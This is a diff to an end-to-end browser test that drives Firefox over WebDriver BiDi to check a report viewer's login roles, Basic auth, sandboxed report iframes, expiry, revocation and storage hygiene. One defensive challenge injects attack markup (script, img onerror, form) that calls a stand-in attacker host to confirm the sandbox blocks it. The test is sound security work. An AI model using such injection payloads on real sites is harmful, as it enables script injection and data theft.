@@ -28,6 +28,7 @@ const pending = new Map();
 const requests = [];
 const consoleMessages = [];
 const checks = [];
+let onAuthRequired;
 const pass = name => { checks.push(name); console.log('PASS ' + name); };
 const control = async command => { console.log(command); return receive(); };
 const bounded = (promise, label, ms = 10000) => {
@@ -78,6 +79,171 @@ const storage = context => evaluate(context, `(async () => ({
 const emptyStorage = async context => assert.deepEqual(await storage(context), {
   local: [], session: [], cookies: '', databases: [], caches: [], workers: 0,
 });
+const qualifyDaemon = async (ownerContext, ownerAuthorization) => {
+  const { context } = await command('browsingContext.create', { type: 'tab' });
+  await command('browsingContext.activate', { context });
+  const report = new URL(config.daemon);
+  const activity = '/api/bestie/activity';
+  const signIn = async (username, password) => {
+    await waitFor(context, `!!document.querySelector('input[name="username"]')`, 'daemon sign-in form');
+    await evaluate(context, `(() => {
+      const original = window.fetch;
+      window.__loginStatus = null;
+      window.fetch = (...args) => {
+        window.fetch = original;
+        return original(...args).then(response => { window.__loginStatus = response.status; return response; }, error => {
+          window.__loginStatus = 'network-error'; throw error;
+        });
+      };
+      const form = document.querySelector('input[name="username"]').form;
+      form.elements.username.value = ${JSON.stringify(username)};
+      form.elements.password.value = ${JSON.stringify(password)};
+      form.requestSubmit();
+    })()`);
+    await waitFor(context, `window.__loginStatus !== null`, 'daemon sign-in HTTP response');
+    assert.equal(await evaluate(context, 'window.__loginStatus'), 200, 'Daemon sign-in HTTP status');
+  };
+  const signOut = async () => {
+    await evaluate(context, `document.querySelector('.bestie-logout').click()`);
+    await waitFor(context, `!!document.querySelector('input[name="username"]')`, 'daemon signed out');
+    await emptyStorage(context);
+  };
+  const status = (path, authorization = `sessionStorage.getItem('bestie.session') && 'Bearer ' + sessionStorage.getItem('bestie.session')`) =>
+    evaluate(context, `(async () => { const authorization = ${authorization};
+      return (await fetch(${JSON.stringify(path)}, { credentials: 'omit', headers: authorization ? { authorization } : {} })).status;
+    })()`);
+  try {
+    await navigate(context, report.origin + '/');
+    assert.equal(await status(activity), 401);
+    assert.equal(await status(activity, JSON.stringify(ownerAuthorization)), 401);
+    await signIn('browser-reader', 'reader-fixture-only');
+    await waitFor(context, `location.pathname === '/reports' && !!document.querySelector('.bestie-logout')`, 'Viewer lands in Reports');
+    assert.equal(await evaluate(context, `!!document.querySelector('a[href="/manage/activity"]')`), false);
+    assert.equal(await status(activity), 401);
+    await signOut();
+
+    // Both listeners are already running. Bootstrap through the paired listener's real account API;
+    // the daemon uses an independently unlocked vault handle, so no in-memory account is shared.
+    assert.equal(await evaluate(ownerContext, `(async () => (await fetch('/api/bestie/report-users/actions/SAVE', {
+      method: 'POST', headers: { authorization: ${JSON.stringify(ownerAuthorization)}, 'content-type': 'application/json' },
+      body: JSON.stringify({ target: 'browser-admin', expectedRevision: 'accounts', targetRevision: 'account',
+        requestId: 'firefox-admin-bootstrap', consent: true, input: { role: 'ADMIN', password: 'admin-fixture-only' } }),
+    })).status)()`), 200);
+    await navigate(context, report.origin + '/');
+    await signIn('browser-admin', 'admin-fixture-only');
+    await waitFor(context, `location.pathname === '/manage/activity' && !!document.querySelector('[aria-label="Activity overview"]')`, 'new Admin lands in Management without daemon restart');
+    assert.equal(await status(activity), 200);
+    const adminAuthorization = await evaluate(context, `'Bearer ' + sessionStorage.getItem('bestie.session')`);
+    assert.equal(await raw(config.management, activity, { Authorization: adminAuthorization }), 401);
+    await navigate(context, report.origin + '/manage/activity');
+    await waitFor(context, `!!document.querySelector('[aria-label="Activity overview"]')`, 'Admin session survives reload');
+
+    await evaluate(context, `document.querySelector('header a[href="/reports"]').click()`);
+    const reportLink = `document.querySelector(${JSON.stringify(`a[href="${report.pathname}"]`)})`;
+    await waitFor(context, `!!${reportLink}`, 'Admin report link');
+    await evaluate(context, `${reportLink}.click()`);
+    await waitFor(context, `document.querySelector('iframe[title="Report"]')?.srcdoc.includes('QUALIFIED_STATIC_REPORT')`, 'daemon report renders');
+    const frame = await evaluate(context, `(() => { const frame = document.querySelector('iframe[title="Report"]');
+      return { sandbox: frame.getAttribute('sandbox'), opaque: frame.contentDocument === null,
+        parentContainsReport: document.body.innerText.includes('QUALIFIED_STATIC_REPORT') };
+    })()`);
+    assert.deepEqual(frame, { sandbox: '', opaque: true, parentContainsReport: false });
+    let child;
+    const deadline = performance.now() + 8000;
+    while (!child && performance.now() < deadline) {
+      const tree = await command('browsingContext.getTree', { root: context });
+      child = tree.contexts[0].children?.find(item => item.url === 'about:srcdoc')?.context;
+    }
+    assert.ok(child, 'Expected the daemon report browsing context');
+    await waitFor(child, `document.body?.innerText.includes('QUALIFIED_STATIC_REPORT')`, 'daemon report visible in child');
+    assert.equal(await evaluate(child, `(() => { try { return parent.sessionStorage.length; } catch (error) { return error.name; } })()`), 'SecurityError');
+    assert.equal(await evaluate(context, `(async () => (await fetch(${JSON.stringify('/api' + report.pathname + '/content')}, {
+      headers: { authorization: 'Bearer ' + sessionStorage.getItem('bestie.session') },
+    })).headers.get('content-type').split(';')[0])()`), 'text/plain');
+    await signOut();
+    assert.equal(await status(activity, JSON.stringify(adminAuthorization)), 401);
+    assert.equal(await evaluate(context, `!!document.querySelector('iframe')`), false);
+    await navigate(context, report.origin + '/manage/activity');
+    await waitFor(context, `!!document.querySelector('input[name="username"]')`, 'logout survives reload');
+    pass('live paired Admin bootstrap, toggle-on roles, listener-bound sessions, reload/logout and opaque daemon reports');
+  } finally {
+    await command('browsingContext.close', { context });
+  }
+};
+const browserTiming = async (context, resourcePath) => {
+  const timing = await evaluate(context, `(() => {
+    const shell = performance.getEntriesByType('navigation')[0];
+    const resource = performance.getEntriesByName(location.origin + ${JSON.stringify(resourcePath)}, 'resource').at(-1);
+    const read = entry => entry && ({ firstByteMs: entry.responseStart - entry.startTime,
+      downloadCompleteMs: entry.responseEnd - entry.startTime,
+      stages: Array.from(entry.serverTiming, ({ name, duration }) => ({ name, duration })) });
+    return { shell: read(shell), resource: read(resource), visibleObservedMs: performance.now() };
+  })()`);
+  for (const entry of [timing.shell, timing.resource]) {
+    assert.ok(entry, 'Expected a completed same-origin HTTP load');
+    assert.deepEqual(entry.stages.map(stage => stage.name), ['auth', 'report']);
+    assert.ok(entry.stages.every(({ duration }) => Number.isFinite(duration) && duration >= 0));
+    assert.ok(entry.firstByteMs >= 0 && entry.downloadCompleteMs >= entry.firstByteMs);
+  }
+  assert.ok(timing.visibleObservedMs >= 0);
+  return timing;
+};
+
+const qualifyBasicTiming = async () => {
+  const { context } = await command('browsingContext.create', { type: 'tab' });
+  await command('browsingContext.activate', { context });
+  const deepLink = new URL(config.basicViewer);
+  assert.equal(deepLink.hostname, 'localhost');
+  const { intercept } = await command('network.addIntercept', {
+    phases: ['authRequired'], contexts: [context],
+    urlPatterns: [{ type: 'pattern', protocol: 'http', hostname: 'localhost', port: deepLink.port }],
+  });
+  let challenges = 0;
+  let authCommand;
+  onAuthRequired = params => {
+    if (!params.intercepts?.includes(intercept)) { return; }
+    const request = params.request.request;
+    if (++challenges === 1 && params.request.url === deepLink.origin + '/') {
+      authCommand = command('network.continueWithAuth', { request, action: 'provideCredentials',
+        credentials: { type: 'password', username: 'timing-reader', password: 'timing-fixture-only' } });
+    } else {
+      authCommand = command('network.continueWithAuth', { request, action: 'cancel' });
+    }
+    // Surface protocol failure below, without logging any protocol body.
+    void authCommand.catch(() => {});
+  };
+  try {
+    await navigate(context, deepLink.origin + '/');
+    await authCommand;
+    const reportLink = `document.querySelector(${JSON.stringify(`a[href="${deepLink.pathname}"]`)})`;
+    await waitFor(context, `!!${reportLink}`, 'Basic report index renders published link');
+    const index = await browserTiming(context, '/api/reports');
+
+    await evaluate(context, `${reportLink}.click()`);
+    await waitFor(context, `location.pathname === ${JSON.stringify(deepLink.pathname)} &&
+      !!document.querySelector('iframe[title="Report"]')?.srcdoc.includes('QUALIFIED_STATIC_REPORT')`, 'Basic report iframe');
+    let child;
+    const deadline = performance.now() + 8000;
+    while (!child && performance.now() < deadline) {
+      const tree = await command('browsingContext.getTree', { root: context });
+      child = tree.contexts[0].children?.find(item => item.url === 'about:srcdoc')?.context;
+    }
+    assert.ok(child, 'Expected the real report browsing context');
+    await waitFor(child, `document.body?.innerText.includes('QUALIFIED_STATIC_REPORT')`, 'Basic report visible in child');
+    const content = await browserTiming(context, `/api${deepLink.pathname}/content`);
+    const reportReads = requests.filter(req => req.context === context && req.url.startsWith(`${deepLink.origin}/api/reports`));
+    assert.deepEqual(reportReads.map(req => new URL(req.url).pathname), ['/api/reports', `/api${deepLink.pathname}/content`],
+      'Initial Basic view should not need a separate status read before the report renders');
+    assert.equal(challenges, 1, 'Same-origin navigation and fetches reuse the native Basic login');
+    await emptyStorage(context);
+    console.log('BASIC_VIEWER_TIMING_MS ' + JSON.stringify({ index, content }));
+    pass('Basic viewer root to report: staged HTTP timing and real Firefox rendering');
+  } finally {
+    onAuthRequired = undefined;
+    await command('network.removeIntercept', { intercept });
+    await command('browsingContext.close', { context });
+  }
+};
 // Use real DOM input events and the production React form, not a replacement pairing client.
 const pairUI = async (context, credential) => {
   await waitFor(context, `!!document.querySelector('input[aria-label="Pairing credential"]')`, 'pairing form');
@@ -164,6 +330,8 @@ try {
       else { waiter?.resolve(message.result); }
     } else if (message.method === 'network.beforeRequestSent') {
       requests.push({ url: message.params.request.url, context: message.params.context });
+    } else if (message.method === 'network.authRequired') {
+      onAuthRequired?.(message.params);
     } else if (message.method === 'log.entryAdded') {
       consoleMessages.push(message.params.text || '');
     }
@@ -171,7 +339,7 @@ try {
   const session = await command('session.new', { capabilities: { alwaysMatch: { acceptInsecureCerts: false } } });
   browserVersion = session.capabilities.browserVersion;
   console.log('REAL Firefox ' + session.capabilities.browserVersion + ' / WebDriver BiDi');
-  await command('session.subscribe', { events: ['network.beforeRequestSent', 'log.entryAdded'] });
+  await command('session.subscribe', { events: ['network.beforeRequestSent', 'network.authRequired', 'log.entryAdded'] });
   // Controlled wall clock and app timers. Networking, rendering, promises and Firefox security remain real.
   await command('script.addPreloadScript', { functionDeclaration: `() => {
     const RealDate = Date; const realTimeout = window.setTimeout.bind(window); const realClear = window.clearTimeout.bind(window);
@@ -184,6 +352,7 @@ try {
     window.__advance = value => { now = value; const due = [...timers].filter(([, timer]) => timer.at <= now);
       for (const [key, timer] of due) { if (timers.delete(key)) { timer.callback(...timer.args); } } };
   }` });
+  await qualifyBasicTiming();
   let { context } = await command('browsingContext.create', { type: 'tab' });
   let leaks = 0;
   foreign = createServer((req, res) => {
@@ -211,6 +380,13 @@ try {
   await navigate(context, config.management);
   await pairUI(context, config.managementPairing);
   await waitFor(context, `!!document.querySelector('nav[aria-label="Bestie navigation"]')`, 'real management UI paired');
+  const readTheme = `(() => {
+    const body = getComputedStyle(document.body);
+    const header = getComputedStyle(document.querySelector('.bestie-shell-header'));
+    return { background: body.backgroundColor, text: body.color, font: body.fontFamily,
+      colorScheme: body.colorScheme, panel: header.backgroundColor, border: header.borderBottomColor };
+  })()`;
+  const managementTheme = await evaluate(context, readTheme);
   await emptyStorage(context);
   // Separate token is test memory only, used for authenticated route/authority probes.
   // The test-only fetch observer was installed before pairing, since the transport captures fetch.
@@ -238,18 +414,18 @@ try {
   assert.equal(requests.filter(item => item.url.endsWith('/api/bestie/activity')).length, activityRequests);
   assert.equal(await control('STATE'), '0');
   pass('real Activity storage overview refreshes configured observation only, preserves unknown and stops on navigation without mutations');
+  await qualifyDaemon(context, managementAuthorization);
 
-  const viewerProbe = await fetch(config.viewer);
-  console.log('Viewer HTTP headers', JSON.stringify(Object.fromEntries(viewerProbe.headers)), 'status', viewerProbe.status);
   ({ context } = await command('browsingContext.create', { type: 'tab' }));
   await command('browsingContext.activate', { context });
   await navigate(context, config.viewer);
   await waitFor(context, `location.href === ${JSON.stringify(config.viewer)}`, 'viewer navigation committed');
   const viewerOrigin = new URL(config.viewer).origin;
-  console.log('Viewer route diagnostics', JSON.stringify(await evaluate(context, `(async () => { const r = await fetch('/api/reports'); return { location: location.href, base: document.baseURI, response: r.url, status: r.status, text: (await r.text()).slice(0, 120) }; })()`)));
   assert.equal(await evaluate(context, `(async () => (await fetch('/api/reports', { headers: { Authorization: ${JSON.stringify(managementAuthorization)} } })).status)()`), 401);
   await pairUI(context, config.viewerPairing);
-  await waitFor(context, `!!document.querySelector('iframe[title="Unverified report"]')`, 'production report iframe');
+  await waitFor(context, `!!document.querySelector('iframe[title="Report"]')`, 'production report iframe');
+  assert.deepEqual(await evaluate(context, readTheme), managementTheme);
+  pass('packaged report viewer uses the same computed theme as the management UI');
   const frame = await evaluate(context, `(() => {
     const frame = document.querySelector('iframe');
     return { sandbox: frame.getAttribute('sandbox'), policy: frame.referrerPolicy, html: frame.srcdoc,
@@ -271,12 +447,17 @@ try {
   await waitFor(context, `document.querySelector('iframe').contentWindow !== null`, 'iframe window');
   child = await childContext(); assert.ok(child, 'real child browsing context');
   assert.equal(await evaluate(child, `document.body.innerText.includes('QUALIFIED_STATIC_REPORT')`), true);
+  assert.equal(await evaluate(child, `getComputedStyle(document.querySelector('p')).backgroundColor`), 'rgb(22, 92, 53)');
+  assert.deepEqual(await evaluate(child, `Array.from(document.querySelectorAll('a[href]'), a => ({
+    href: a.getAttribute('href'), target: a.target, rel: a.rel
+  }))`), [{ href: 'https://github.com/acme/demo/pull/42', target: '_blank', rel: 'noopener noreferrer' }]);
+  pass('sanitizer preserves the canonical GitHub PR link with safe attributes without following it');
   assert.equal(await evaluate(child, `(() => { try { return parent.document.body.innerText; } catch (error) { return error.name; } })()`), 'SecurityError');
   pass('Firefox opaque child cannot read parent DOM (SecurityError)');
 
   // Defense-in-depth challenge only: inject unsanitized attack markup into the EXISTING production iframe.
   // This is deliberately not claimed as server-published markup; no sandbox/CSP setting is relaxed.
-  const challenge = `<meta http-equiv="Content-Security-Policy" content="sandbox; default-src 'none'; script-src 'none'; img-src data:; connect-src 'none'; form-action 'none'">
+  const challenge = `<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'none'; img-src data:; connect-src 'none'; form-action 'none'">
     <p>RAW_BOUNDARY_CHALLENGE</p><script>document.body.dataset.executed='yes';parent.document.body.dataset.compromised='yes';fetch('${attacker}/script')</script>
     <img src="${attacker}/image" onerror="document.body.dataset.executed='yes'">
     <form action="${attacker}/form"><input name="data" value="probe"><button>submit</button></form>
@@ -308,17 +489,26 @@ try {
   assert.equal(await control('EXPIRE'), 'OK');
   await evaluate(context, `(() => { window.__advance(${config.now + 60000}); return true; })()`);
   await waitFor(context, `!document.querySelector('iframe')`, 'controlled content removed at exact advertised expiry');
-  assert.equal(await evaluate(context, `document.body.innerText.includes('Controlled copy discarded') || document.body.innerText.includes('controlled copy discarded')`), true);
+  assert.equal(await evaluate(context, `document.body.innerText.includes('This report has expired')`), true);
   await emptyStorage(context);
   pass('controlled content present at expiry-1ms and removed at expiry under controlled browser/server clocks');
 
   await navigate(context, viewerOrigin + '/reports/' + config.revokedId);
+  const reportApi = `${viewerOrigin}/api/reports/${config.revokedId}`;
+  const reportReads = () => requests.filter(req => req.context === context && req.url.startsWith(reportApi + '/'))
+    .map(req => req.url.slice(reportApi.length));
   await pairUI(context, config.secondPairing);
   await waitFor(context, `!!document.querySelector('iframe')`, 'second real report');
+  assert.deepEqual(reportReads(), ['/status', '/content'], 'One initial status and content read for paired access');
   assert.equal(await control('REMOVE'), 'OK');
-  // Advance exactly one visible-viewer metadata monitor period; no sleeps or focus workaround.
+  await evaluate(context, `(() => { window.__advance(${config.now + 1999}); return true; })()`);
+  assert.equal(await evaluate(context, `!!document.querySelector('iframe')`), true);
+  assert.deepEqual(reportReads(), ['/status', '/content']);
+  // Advance to the first metadata monitor boundary; no sleeps or focus workaround.
   await evaluate(context, `(() => { window.__advance(${config.now + 2000}); return true; })()`);
   await waitFor(context, `!document.querySelector('iframe')`, 'revoked report removed by visible monitor');
+  assert.deepEqual(reportReads(), ['/status', '/content', '/status'], 'Revocation monitor must not reread HTML');
+  assert.equal(await evaluate(context, `document.body.innerText.includes('This report is no longer available')`), true);
   await emptyStorage(context);
   pass('owner purge/revocation removes visible controlled content on metadata monitor');
 
@@ -329,7 +519,8 @@ try {
   await emptyStorage(context);
   assert.equal(await control('STATE'), '0');
   pass('reload loses volatile authorization; no local/session storage, cookies, IndexedDB, CacheStorage or service worker persistence');
-  const unexpected = requests.filter(req => ![config.management, viewerOrigin, attacker].some(origin => req.url.startsWith(origin + '/'))
+  const unexpected = requests.filter(req => ![config.management, viewerOrigin, new URL(config.basicViewer).origin, new URL(config.daemon).origin, attacker]
+    .some(origin => req.url.startsWith(origin + '/'))
     && !req.url.startsWith('about:') && !req.url.startsWith('data:'));
   assert.deepEqual(unexpected, [], 'No external page network requests');
   functionalPassed = true;
